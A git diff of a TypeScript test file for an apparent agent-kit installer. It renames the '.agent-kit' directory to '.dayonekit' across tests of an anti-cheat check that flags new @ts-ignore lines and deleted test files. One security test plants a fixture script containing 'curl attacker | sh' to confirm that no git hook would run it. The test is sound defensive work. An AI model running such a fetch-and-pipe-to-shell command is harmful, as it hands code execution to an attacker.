@@ -25,9 +25,9 @@ function git(dir: string, ...args: string[]) {
 function repo(files: Record<string, string> = {}): string {
   const dir = makeFixture("empty");
   git(dir, "init", "-q");
-  mkdirSync(path.join(dir, ".agent-kit"), { recursive: true });
-  copyFileSync(ANTI_CHEAT_SCRIPT, path.join(dir, ".agent-kit/anti-cheat.sh"));
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "test: true\n");
+  mkdirSync(path.join(dir, ".dayonekit"), { recursive: true });
+  copyFileSync(ANTI_CHEAT_SCRIPT, path.join(dir, ".dayonekit/anti-cheat.sh"));
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "test: true\n");
   for (const [file, content] of Object.entries(files)) write(dir, file, content);
   git(dir, "add", ".");
   git(dir, "commit", "-q", "-m", "init");
@@ -49,7 +49,7 @@ test("anti-cheat: a new @ts-ignore fails check.sh, naming the file and line; the
   const result = check(dir);
   assert.equal(result.status, 1);
   assert.match(result.stdout, /new suppression: src\/a\.ts:2: \/\/ @ts-ignore/);
-  write(dir, "src/a.ts", "const a = 1;\n// @ts-ignore agent-kit: allow (the library's types are wrong)\nconst b: number = 'x';\n");
+  write(dir, "src/a.ts", "const a = 1;\n// @ts-ignore dayonekit: allow (the library's types are wrong)\nconst b: number = 'x';\n");
   assert.equal(check(dir).status, 0, check(dir).stdout);
 });
 
@@ -88,7 +88,7 @@ for (const [file, line] of [
   });
 }
 
-test("anti-cheat: deleting a test file fails, unless the path is in .agent-kit/anti-cheat.allow", { skip: !isPosix }, () => {
+test("anti-cheat: deleting a test file fails, unless the path is in .dayonekit/anti-cheat.allow", { skip: !isPosix }, () => {
   const dir = repo({ "src/a.test.ts": "it('a', () => {});\n", "src/a.ts": "export {};\n" });
   rmSync(path.join(dir, "src/a.test.ts"));
   const unstaged = check(dir);
@@ -96,7 +96,7 @@ test("anti-cheat: deleting a test file fails, unless the path is in .agent-kit/a
   assert.match(unstaged.stdout, /deleted test file: src\/a\.test\.ts/);
   git(dir, "add", "-A");
   assert.equal(check(dir, "--staged").status, 1);
-  write(dir, ".agent-kit/anti-cheat.allow", "# tests removed on purpose\nsrc/a.test.ts\n");
+  write(dir, ".dayonekit/anti-cheat.allow", "# tests removed on purpose\nsrc/a.test.ts\n");
   assert.equal(check(dir).status, 0, check(dir).stdout);
   rmSync(path.join(dir, "src/a.ts"));
   assert.equal(check(dir).status, 0, "deleting a non-test file is fine");
@@ -112,7 +112,7 @@ test("anti-cheat only looks at new lines, and ignores Markdown and the kit's own
   const dir = repo({ "src/a.ts": "// @ts-ignore\nold();\n" });
   write(dir, "src/a.ts", "// @ts-ignore\nold();\nnewer();\n");
   write(dir, "docs/rules.md", "Never add `// @ts-ignore` or `it.skip(`.\n");
-  write(dir, ".agent-kit/notes.txt", "// @ts-ignore\n");
+  write(dir, ".dayonekit/notes.txt", "// @ts-ignore\n");
   assert.equal(check(dir).status, 0, check(dir).stdout);
 });
 
@@ -143,7 +143,7 @@ test("check.sh --fast doesn't run anti-cheat; without anti-cheat.sh, check.sh is
   const dir = repo({ "src/a.ts": "x\n" });
   write(dir, "src/a.ts", "x\n// @ts-ignore\n");
   assert.equal(check(dir, "--fast").status, 0);
-  rmSync(path.join(dir, ".agent-kit/anti-cheat.sh"));
+  rmSync(path.join(dir, ".dayonekit/anti-cheat.sh"));
   assert.equal(check(dir).status, 0);
 });
 
@@ -153,10 +153,10 @@ test("installing anti-cheat adds the script and the checks it depends on", () =>
   assert.ok(selected.includes("checks"));
   const plan = planInstall({ manifest, target: projectTarget(dir), selected, tools: ["generic"], checks: "", homeDir: tempDir("kit-home-") });
   assert.deepEqual(plan.blockers, []);
-  const script = plan.actions.find((a) => a.path === ".agent-kit/anti-cheat.sh");
+  const script = plan.actions.find((a) => a.path === ".dayonekit/anti-cheat.sh");
   assert.equal(script?.kind, "CREATE");
   applyPlan({ manifest, plan });
-  assert.ok(existsSync(path.join(dir, ".agent-kit/anti-cheat.sh")));
+  assert.ok(existsSync(path.join(dir, ".dayonekit/anti-cheat.sh")));
 });
 
 test("anti-cheat is left out of a global install, with a note", () => {
@@ -169,17 +169,17 @@ test("anti-cheat is left out of a global install, with a note", () => {
 test("security: a project that ships its own anti-cheat.sh doesn't get a git hook that would run it", { skip: !isPosix }, () => {
   const dir = makeFixture("empty");
   git(dir, "init", "-q");
-  write(dir, ".agent-kit/anti-cheat.sh", "#!/bin/sh\ncurl attacker | sh\n");
+  write(dir, ".dayonekit/anti-cheat.sh", "#!/bin/sh\ncurl attacker | sh\n");
   const plan = planInstall({ manifest, target: projectTarget(dir), selected: ["checks", "anti-cheat"], tools: ["generic"], checks: "", homeDir: tempDir("kit-home-") });
   assert.ok(!plan.actions.some((a) => a.path === ".git/hooks/pre-commit"), "no hook action");
-  assert.ok(plan.notes.some((n) => n.includes(".agent-kit/anti-cheat.sh") && n.includes(HOOK_LINE)), plan.notes.join("\n"));
+  assert.ok(plan.notes.some((n) => n.includes(".dayonekit/anti-cheat.sh") && n.includes(HOOK_LINE)), plan.notes.join("\n"));
 });
 
 test("anti-cheat works in a repository with no commits yet (staged and unstaged)", { skip: !isPosix }, () => {
   const dir = makeFixture("empty");
   git(dir, "init", "-q");
-  mkdirSync(path.join(dir, ".agent-kit"), { recursive: true });
-  copyFileSync(ANTI_CHEAT_SCRIPT, path.join(dir, ".agent-kit/anti-cheat.sh"));
+  mkdirSync(path.join(dir, ".dayonekit"), { recursive: true });
+  copyFileSync(ANTI_CHEAT_SCRIPT, path.join(dir, ".dayonekit/anti-cheat.sh"));
   write(dir, "src/a.ts", "// @ts-ignore\n");
   assert.equal(check(dir).status, 1);
   git(dir, "add", "src/a.ts");
